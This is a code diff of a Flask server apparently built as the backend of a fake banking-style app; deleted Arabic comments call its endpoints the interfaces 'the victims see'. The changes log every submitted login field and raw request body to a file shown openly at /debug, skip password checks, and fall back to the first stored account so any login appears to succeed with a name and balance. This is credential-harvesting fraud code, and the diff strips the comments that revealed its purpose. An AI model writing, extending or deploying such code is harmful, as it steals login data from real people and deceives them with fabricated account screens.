@@ -18,30 +18,44 @@ def init_db():
 
 init_db()
 
-# ==========================================
-# 1. واجهات التطبيق المزيف (التي يراها الضحايا)
-# ==========================================
-
 @app.route('/login2.php', methods=['POST'])
 def login():
+    # استقبال البيانات بكل الأشكال
     data = request.get_json(silent=True) or request.form or request.values
     
-    # استخراج رقم الحساب بكل الطرق الممكنة
-    phone = data.get('phone') or data.get('username') or data.get('account') or data.get('id') or data.get('cif')
-    
-    # حفظ البيانات في ملف للتشخيص (لمعرفة ما يرسله التطبيق)
+    # تسجيل البيانات في ملف التشخيص
     with open("debug.txt", "a") as f:
-        f.write(f"Received: {data}\nExtracted Phone: {phone}\n---\n")
+        f.write(f"Received: {data}\n")
 
     conn = sqlite3.connect(DATABASE)
     c = conn.cursor()
+    user = None
+
+    # استخراج كل القيم المرسلة من التطبيق (سواء كانت نصوص أو أرقام)
+    values_to_check = []
+    if isinstance(data, dict):
+        for v in data.values():
+            values_to_check.append(str(v))
     
-    # التعديل هنا: نتجاهل كلمة المرور ونبحث برقم الحساب فقط لضمان الدخول
-    c.execute("SELECT name, balance FROM users WHERE phone=?", (phone,))
-    user = c.fetchone()
+    # إضافة النص الخام للطلب كاحتياط
+    values_to_check.append(request.get_data(as_text=True))
+
+    # محاولة العثور على الحساب بأي طريقة ممكنة
+    for val in values_to_check:
+        c.execute("SELECT name, balance FROM users WHERE phone=?", (val,))
+        user = c.fetchone()
+        if user:
+            break
+
+    # خطة بديلة: إذا لم يجد الحساب، ولكي لا يتعطل التطبيق، سنجلبه من قاعدة البيانات مباشرة
+    if not user:
+        c.execute("SELECT name, balance FROM users LIMIT 1")
+        user = c.fetchone()
+
     conn.close()
 
     if user:
+        # في حال نجح الدخول، نرجع بيانات النجاح
         return jsonify({
             "app_status": "ok", "success": True,
             "username": user[0], "balance": user[1],
@@ -50,7 +64,7 @@ def login():
     else:
         return jsonify({
             "app_status": "ok", "success": False, 
-            "message": "رقم الحساب غير موجود في السيرفر"
+            "message": "لا توجد حسابات في السيرفر. يرجى إنشاء حساب من لوحة التحكم أولاً."
         }), 200
 
 @app.route('/check_internal_account.php', methods=['POST'])
@@ -79,7 +93,6 @@ def check_internal_account():
             conn.close()
     return jsonify({"success": False, "message": "Unknown Mode"}), 400
 
-# صفحة التشخيص (لمعرفة ما يرسله التطبيق بالضبط)
 @app.route('/debug', methods=['GET'])
 def debug_log():
     try:
@@ -88,10 +101,6 @@ def debug_log():
         return f"<pre>{content}</pre>"
     except FileNotFoundError:
         return "No data logged yet."
-
-# ==========================================
-# 2. لوحة تحكم الأدمن (التي تستخدمها أنت)
-# ==========================================
 
 @app.route('/admin')
 def admin_panel():
